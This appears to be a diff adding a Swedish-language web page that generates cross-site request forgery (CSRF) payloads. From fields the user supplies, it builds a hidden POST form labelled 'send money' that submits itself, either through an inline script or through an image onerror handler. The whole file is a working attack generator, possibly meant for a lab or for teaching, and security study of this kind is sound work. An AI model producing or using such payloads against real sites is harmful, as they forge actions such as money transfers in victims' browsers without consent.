@@ -1,0 +1,74 @@
+<h2>Skapa CSRF-formulär</h2>
+<form id="csrfForm">
+  <div id="inputsContainer">
+    <!-- Dynamiska inputs kommer att läggas till här -->
+  </div>
+  <button type="button" onclick="addInput()">Lägg till input</button>
+  
+  <label for="attackType">Välj Attack Typ:</label>
+  <select id="attackType" onchange="toggleSrcInput()">
+    <option value="submit">Automatisk Submit</option>
+    <option value="img">Bildfel Submit</option>
+  </select>
+  
+  <!-- Dolt input-fält för img src, visas endast för Bildfel Submit -->
+  <div id="srcInputContainer" style="display: none;">
+    Bild SRC: <input type="text" id="imgSrc" placeholder="URL till bild">
+  </div>
+  
+  <button type="button" onclick="generateForm()">Generera Formulär</button>
+</form>
+
+<h3>Genererad HTML-kod:</h3>
+<textarea id="generatedHtml" rows="10" cols="50"></textarea>
+
+<script>
+  function addInput() {
+    const container = document.getElementById('inputsContainer');
+    const inputDiv = document.createElement('div');
+    inputDiv.innerHTML = `
+      Namn: <input type="text" class="inputName" placeholder="Namn på fältet">
+      Värde: <input type="text" class="inputValue" placeholder="Värde">
+      <button type="button" onclick="removeInput(this)">Ta bort</button>
+    `;
+    container.appendChild(inputDiv);
+  }
+
+  function removeInput(button) {
+    button.parentElement.remove();
+  }
+
+  function toggleSrcInput() {
+    const attackType = document.getElementById('attackType').value;
+    const srcInputContainer = document.getElementById('srcInputContainer');
+    if (attackType === 'img') {
+      srcInputContainer.style.display = 'block';
+    } else {
+      srcInputContainer.style.display = 'none';
+    }
+  }
+
+  function generateForm() {
+    const names = document.querySelectorAll('.inputName');
+    const values = document.querySelectorAll('.inputValue');
+    const attackType = document.getElementById('attackType').value;
+    const imgSrc = document.getElementById('imgSrc').value;
+
+    let formHtml = `<form action="/simulate-csrf" method="POST" style="display:none;">`;
+
+    names.forEach((nameElement, index) => {
+      const valueElement = values[index];
+      formHtml += `<input type="hidden" name="${nameElement.value}" value="${valueElement.value}" />`;
+    });
+
+    formHtml += `<input type="submit" value="Skicka Pengar" /></form>`;
+
+    if (attackType === 'submit') {
+      formHtml += `<script>document.forms[0].submit();<\/script>`;
+    } else if (attackType === 'img') {
+      formHtml += `<img src="${imgSrc}" onerror="document.forms[0].submit()">`;
+    }
+
+    document.getElementById('generatedHtml').textContent = formHtml;
+  }
+</script>
